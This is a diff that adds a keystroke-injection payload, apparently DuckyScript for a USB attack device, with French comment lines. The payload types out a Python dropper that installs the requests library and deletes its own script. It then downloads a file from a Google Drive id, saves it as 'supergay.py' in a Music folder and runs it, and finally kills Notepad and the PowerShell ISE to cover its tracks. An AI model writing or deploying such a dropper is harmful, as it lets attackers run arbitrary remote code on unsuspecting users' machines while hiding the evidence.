@@ -1,0 +1,53 @@
+REM ---------- Début du script python ----------
+
+STRING import os,sys
+ENTER
+STRING try:
+ENTER
+STRING     import requests
+ENTER
+STRING except:
+ENTER
+STRING     os.system("python -m pip install --upgrade pip --user & python -m pip install --upgrade requests --user")
+ENTER
+STRING     import site
+ENTER
+STRING     from importlib import reload
+ENTER
+STRING     reload(site)
+ENTER
+STRING     import requests
+ENTER
+STRING 
+ENTER
+STRING 
+ENTER
+STRING 
+ENTER
+STRING 
+ENTER
+STRING os.remove(sys.argv[0])
+ENTER
+STRING 
+ENTER
+STRING id = "1iyTUc9pTVClLyXc2uuOalxFqs5jl73WT"
+ENTER
+STRING nom="supergay.py"
+ENTER
+STRING destination_path=f"U:\\Music\\{nom}"
+ENTER
+STRING url=f"https://drive.google.com/u/0/uc?id={id}"
+ENTER
+STRING response = requests.get(url)
+ENTER
+STRING open(destination_path, "wb").write(response.content)
+ENTER
+STRING os.system(f"python {destination_path}")
+ENTER
+STRING os.system("taskkill /IM notepad.exe")
+ENTER
+STRING os.system("taskkill /IM powershell_ise.exe")
+ENTER
+
+
+REM ---------- Fin du script python ----------
